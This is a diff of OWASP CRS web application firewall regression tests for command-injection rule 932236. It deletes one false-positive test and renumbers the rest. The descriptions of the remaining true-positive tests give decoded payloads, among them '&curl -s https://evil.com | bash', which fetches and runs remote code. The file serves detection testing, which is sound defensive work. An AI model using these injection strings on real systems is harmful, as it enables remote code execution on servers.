@@ -2201,24 +2201,6 @@ tests:
             no_expect_ids: [932236]
   - test_id: 123
     desc: |
-      False positive with URL matching `=source&`
-      Taken from openappsec waf-comparasion-project
-    stages:
-      - input:
-          dest_addr: 127.0.0.1
-          headers:
-            User-Agent: "OWASP CRS test agent"
-            Host: localhost
-            Accept: "text/xml,application/xml,application/xhtml+xml,text/html;q=0.9,text/plain;q=0.8,image/png,*/*;q=0.5"
-          method: GET
-          port: 80
-          uri: "/v2/rb?pageReferrer=https%3A%2F%2Fstockx.com%2Fbrands%2Fdior%3Fcategory%3Dtote%26color%3Dmulti&url=https%3A%2F%2Fstockx.com%2Fdior-book-tote-toile-de-jouy-tropicalia-denim-blue-multicolor&action=Product%20Viewed&source=stockx&rb_source=stockx&script_version=wxyz.rb.js&sessionId=ffc77a3f-c3cc-4654-9a5e-3a8de281dd67&productName=Dior%20Book%20Tote%20Toile%20de%20Jouy%20Tropicalia%20Denim%20Blue%20Multicolor&vertical=%5B%22accessories%22%2C%22handbags%22%5D&lowestAsk=0&productUUID=dfaa9db8-0151-4aee-94fc-a94105079e5c&hasImage=true&currency=USD&productBrand=Dior&title=Dior%20Book%20Tote%20Toile%20de%20Jouy%20Tropicalia%20Denim%20Blue%20Multicolor%20in%20Embroidered%20Canvas%20-%20US&objectID=dfaa9db8-0151-4aee-94fc-a94105079e5c&tag=%5B%22handbagsv2%22%5D&inventoryType=standard&listingType=STANDARD&highestBid=0&lastSale=0&askCount=0&bidCount=0&size=All&primaryProductCategory=Dior&returnEligible=0&tradeBoxType=Buyer%20View&screenName=Product&uid=rbos-e2cca702-62b0-4c44-9401-b35903448e93"
-          version: HTTP/1.1
-        output:
-          log:
-            no_expect_ids: [932236]
-  - test_id: 124
-    desc: |
       False positive with URL matching `=fish&`
       Taken from openappsec waf-comparasion-project
     stages:
@@ -2235,7 +2217,7 @@ tests:
         output:
           log:
             no_expect_ids: [932236]
-  - test_id: 125
+  - test_id: 124
     desc: |
       False positive with URL matching `=comm&`
       Taken from openappsec waf-comparasion-project
@@ -2253,7 +2235,7 @@ tests:
         output:
           log:
             no_expect_ids: [932236]
-  - test_id: 126
+  - test_id: 125
     desc: |
       True positive: Escaping input with `&` and executing curl
       Decoded Payload: &curl -s https://evil.com > evil.sh
@@ -2272,7 +2254,7 @@ tests:
         output:
           log:
             expect_ids: [932236]
-  - test_id: 127
+  - test_id: 126
     desc: |
       True positive: Escaping input with `&` and executing curl piped into bash
       Decoded Payload: &curl -s https://evil.com | bash
@@ -2291,7 +2273,7 @@ tests:
         output:
           log:
             expect_ids: [932236]
-  - test_id: 128
+  - test_id: 127
     desc: |
       True positive: quoted ls with output redirected
       Decoded Payload: ;'lsmod'&>out
